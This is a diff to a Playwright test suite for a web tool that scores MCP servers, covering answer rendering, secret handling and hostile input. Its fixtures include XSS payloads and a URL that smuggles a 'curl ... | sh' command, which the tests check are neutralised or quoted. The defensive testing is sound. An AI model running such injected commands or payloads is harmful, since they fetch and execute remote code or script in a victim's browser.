@@ -56,8 +56,8 @@ def fake_server(page, address, tools, reply=None):
 
 
 ANSWERS = {
-    'data': {'content': [{'type': 'text', 'text': json.dumps({'day_of_week': 'Friday', 'is_dst': False, 'orders': [{'name': f'Order {i}', 'total': i} for i in range(25)]})}]},
-    'text': {'content': [{'type': 'text', 'text': '# Call tips\n\nKeep it **short**. See [the guide](https://example.com/guide).\n\n- Greet first\n- Ask one thing\n\n<img src=x onerror=alert(1)>\n\n[bad](javascript:alert(1))'}]},
+    'data': {'content': [{'type': 'text', 'text': json.dumps({'day_of_week': 'Friday', 'big_id': 1234567890123456789, 'pattern': '**/node_modules/**', 'tags': list(range(500)), 'is_dst': False, 'orders': [{'name': f'Order {i}', 'total': i} for i in range(25)]})}]},
+    'text': {'content': [{'type': 'text', 'text': '# Call tips\n\nKeep it **short**. See [the guide](https://example.com/guide).\n\n- Greet first\n- Ask one thing\n\n<img src=x onerror=alert(1)>\n\n[bad](javascript:alert(1))\n\n3. Third\n\n| a | b |\n| 1 | 2 |'}]},
     'flood': {'content': [{'type': 'text', 'text': '_`*' * 50000 + '[' * 200000 + 'a: ' * 50000}]},
     'error': {'isError': True, 'content': [{'type': 'text', 'text': 'No guide named campaign. Pick one of: audit_calls, design_agent, build_workflow, test_agent, billing.'}]},
 }
@@ -76,12 +76,17 @@ def tool_answers(page, name):
         shown = page.inner_text('.an-nice')
         if kind == 'data':
             check('data is shown as labelled rows', 'Day of week' in shown and '{' not in shown and page.locator('.an-list details').count() == 10)
+            check('a long number is shown exactly', '1234567890123456789' in shown)
+            check('a data value keeps every character', '**/node_modules/**' in shown)
+            check('500 short values are not all built at once', page.locator('.an-chips li').count() == 100)
             page.get_by_role('button', name='Show all 25').click()
             check('a long list opens in full', page.locator('.an-list details').count() == 25)
             page.get_by_role('button', name='Raw').click()
-            check('raw shows the exact answer', '"day_of_week": "Friday"' in page.inner_text('.an-body'))
+            check('raw shows the exact answer', page.inner_text('.an-body').strip() == ANSWERS['data']['content'][0]['text'])
         if kind == 'text':
-            check('a document reads as text', '#' not in shown and '**' not in shown and page.locator('.an-text li').count() == 2)
+            check('a document reads as text', '#' not in shown and '**' not in shown and page.locator('.an-text ul li').count() == 2)
+            check('a numbered list keeps its number', page.locator('.an-text ol').get_attribute('start') == '3')
+            check('a table keeps its layout', page.locator('.an-text pre').inner_text().startswith('| a | b |'))
             check('a hostile answer stays text', page.locator('.an img').count() == 0 and page.locator('.an a').count() == 1)
         if kind == 'flood':
             check('a huge answer says it is cut short', 'Raw shows the rest' in shown)
@@ -89,6 +94,19 @@ def tool_answers(page, name):
             check('an error looks like one and lists the choices', page.locator('.an.is-error .an-chips li').count() == 5)
         check(f'the {kind} answer shows within 3 s', time.monotonic() - started < 3)
         check(f'the {kind} answer fits the page', fits(page))
+
+
+def keyed_path(page):
+    secret = 'sk4f9a8b7c6d5e4f3a2b1c'
+    fake_server(page, 'https://path.example.com/', [{'name': 'search', 'inputSchema': {'type': 'object'}}])
+    page.goto(base + '/score/')
+    page.fill('#sc-url', f'https://path.example.com/s/{secret}/mcp')
+    page.press('#sc-url', 'Enter')
+    page.wait_for_selector('.sc-say')
+    check('a key in the path is not kept or shared', secret not in page.evaluate('JSON.stringify(localStorage)') + page.url and page.get_by_role('button', name='Copy link').count() == 0)
+    page.get_by_role('button', name='Copy the fixes for your AI').click()
+    page.wait_for_timeout(200)
+    check('the copied fixes leave a key in the path out', secret not in page.evaluate('navigator.clipboard.readText()'))
 
 
 def keyed_address(page):
@@ -122,10 +140,14 @@ def strange_servers(page):
     page.wait_for_selector('.sc-say')
     check(f'3,000 tools are scored in {time.monotonic() - started:.1f} s', time.monotonic() - started < 15)
     keyed_address(page)
+    keyed_path(page)
     page.route('**/relay', lambda route: route.abort())
     page.goto(base + '/score/?url=' + quote('https://a.example.com/;curl$IFS-s$IFSx.test|sh', safe=''))
     page.wait_for_selector('[data-error]:not([hidden]) code')
     check('a hostile address is quoted in the command', page.inner_text('[data-error] code').startswith("mctop lint 'https://a.example.com/;curl"))
+    page.goto(base + '/score/?url=https://down.example.com/v403/mcp')
+    page.wait_for_selector('[data-error]:not([hidden]) code')
+    check('403 inside an address is not taken for a sign-in', 'sign in' not in page.inner_text('[data-error]'))
 
 
 with sync_playwright() as p:
